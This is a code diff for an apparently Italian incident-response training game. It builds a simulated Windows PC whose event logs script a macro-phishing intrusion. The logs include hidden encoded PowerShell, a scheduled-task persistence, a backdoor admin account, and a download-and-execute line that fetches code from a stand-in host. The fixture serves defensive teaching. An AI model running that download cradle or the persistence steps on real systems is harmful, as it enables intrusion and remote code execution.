@@ -22,7 +22,7 @@ function pcAmm07(): WinSystem {
     fs.mkdirp(d, { owner: 'SYSTEM', group: 'SYSTEM' });
   fs.writeFile('/Windows/System32/drivers/etc/hosts', '# file hosts di Windows\n127.0.0.1 localhost\n', { owner: 'SYSTEM', group: 'SYSTEM' });
   fs.writeFile('/Users/r.costa/Downloads/fattura_novembre.docm', DOCM_CONTENT, u);
-  fs.writeFile('/Users/r.costa/Downloads/listino_2077.pdf', '%PDF-1.7 listino prezzi fornitori\n', u);
+  fs.writeFile('/Users/r.costa/Downloads/listino_2045.pdf', '%PDF-1.7 listino prezzi fornitori\n', u);
   fs.writeFile('/Users/r.costa/Documents/bilancio_q3.xlsx', 'PK foglio di calcolo del bilancio\n', u);
   fs.writeFile('/Users/r.costa/Desktop/promemoria.txt', 'Pagare fattura Kiroshi entro venerdì.\nChiamare la banca per il nuovo IBAN del fornitore.\n', u);
   fs.writeFile(
@@ -83,8 +83,8 @@ function pcAmm07(): WinSystem {
       users: [
         { Name: 'Administrator', Enabled: false, LastLogon: '', Description: 'Account predefinito per l\'amministrazione' },
         { Name: 'Guest', Enabled: false, LastLogon: '', Description: 'Account predefinito per gli ospiti' },
-        { Name: 'r.costa', Enabled: true, LastLogon: '13/11/2077 09:00', Description: 'Rita Costa - Amministrazione' },
-        { Name: 'supporto', Enabled: true, LastLogon: '13/11/2077 09:06', Description: 'Account di assistenza' },
+        { Name: 'r.costa', Enabled: true, LastLogon: '13/11/2045 09:00', Description: 'Rita Costa - Amministrazione' },
+        { Name: 'supporto', Enabled: true, LastLogon: '13/11/2045 09:06', Description: 'Account di assistenza' },
         { Name: 'WDAGUtilityAccount', Enabled: false, LastLogon: '', Description: 'Account di sistema' },
       ],
       groups: {
@@ -97,15 +97,15 @@ function pcAmm07(): WinSystem {
         Users: [{ ObjectClass: 'Group', Name: 'NT AUTHORITY\\Authenticated Users', PrincipalSource: 'Unknown' }],
       },
       events: [
-        { TimeCreated: '13/11/2077 08:59:40', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: r.costa  Logon Type: 2' },
-        { TimeCreated: '13/11/2077 09:02:58', Id: 4688, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A new process has been created. WINWORD.EXE fattura_novembre.docm (parent: OUTLOOK.EXE)' },
-        { TimeCreated: '13/11/2077 09:03:01', Id: 4688, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A new process has been created. powershell.exe -nop -w hidden -enc JABjAD0A... (parent: WINWORD.EXE)' },
-        { TimeCreated: '13/11/2077 09:03:05', Id: 4698, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A scheduled task was created. Task: \\OneDriveSync  By: r.costa' },
-        { TimeCreated: '13/11/2077 09:04:10', Id: 4720, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A user account was created. New account: supporto  By: r.costa' },
-        { TimeCreated: '13/11/2077 09:04:11', Id: 4732, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A member was added to a security-enabled local group. Member: supporto  Group: Administrators  By: r.costa' },
-        { TimeCreated: '13/11/2077 09:06:30', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: supporto  Logon Type: 3  Source: 10.0.3.44' },
-        { TimeCreated: '13/11/2077 10:41:02', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: ARASAKA\\ir-analista  Logon Type: 3  Source: 10.0.1.5' },
-        { TimeCreated: '13/11/2077 09:03:09', Id: 4104, LevelDisplayName: 'Warning', LogName: 'Microsoft-Windows-PowerShell/Operational', Message: "Creating Scriptblock text: $c = New-Object Net.WebClient; iex $c.DownloadString('http://cdn-upd4te.nc:8443/b?id=7f3a')" },
+        { TimeCreated: '13/11/2045 08:59:40', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: r.costa  Logon Type: 2' },
+        { TimeCreated: '13/11/2045 09:02:58', Id: 4688, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A new process has been created. WINWORD.EXE fattura_novembre.docm (parent: OUTLOOK.EXE)' },
+        { TimeCreated: '13/11/2045 09:03:01', Id: 4688, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A new process has been created. powershell.exe -nop -w hidden -enc JABjAD0A... (parent: WINWORD.EXE)' },
+        { TimeCreated: '13/11/2045 09:03:05', Id: 4698, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A scheduled task was created. Task: \\OneDriveSync  By: r.costa' },
+        { TimeCreated: '13/11/2045 09:04:10', Id: 4720, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A user account was created. New account: supporto  By: r.costa' },
+        { TimeCreated: '13/11/2045 09:04:11', Id: 4732, LevelDisplayName: 'Information', LogName: 'Security', Message: 'A member was added to a security-enabled local group. Member: supporto  Group: Administrators  By: r.costa' },
+        { TimeCreated: '13/11/2045 09:06:30', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: supporto  Logon Type: 3  Source: 10.0.3.44' },
+        { TimeCreated: '13/11/2045 10:41:02', Id: 4624, LevelDisplayName: 'Information', LogName: 'Security', Message: 'An account was successfully logged on. Account: ARASAKA\\ir-analista  Logon Type: 3  Source: 10.0.1.5' },
+        { TimeCreated: '13/11/2045 09:03:09', Id: 4104, LevelDisplayName: 'Warning', LogName: 'Microsoft-Windows-PowerShell/Operational', Message: "Creating Scriptblock text: $c = New-Object Net.WebClient; iex $c.DownloadString('http://cdn-upd4te.nc:8443/b?id=7f3a')" },
       ],
     },
   };
@@ -275,7 +275,7 @@ export const PSIR_MISSION: Mission = {
     {
       kind: 'lesson',
       title: 'Il PC dell\'amministrazione',
-      body: `@rook: Ti ricordi PC-AMM-07, il phishing con la macro del turno al SOC di Arasaka? Hanako (L2) ha isolato il PC dalla rete, lasciando aperto solo il canale di gestione. Ti chiede di raccogliere le prove con PowerShell, da remoto, e poi di eseguire il contenimento.
+      body: `@rook: Ti ricordi PC-AMM-07, il phishing con la macro del turno al SOC di Militech? Hanako (L2) ha isolato il PC dalla rete, lasciando aperto solo il canale di gestione. Ti chiede di raccogliere le prove con PowerShell, da remoto, e poi di eseguire il contenimento.
 
 @nyx: \`Enter-PSSession\` apre una console PowerShell **su un altro computer**, attraverso il servizio **WinRM** (Windows Remote Management, porta 5985). Tutto quello che scrivi gira là. È così che lavora un incident responder in un'azienda con mille PC: senza alzarsi dalla sedia.
 
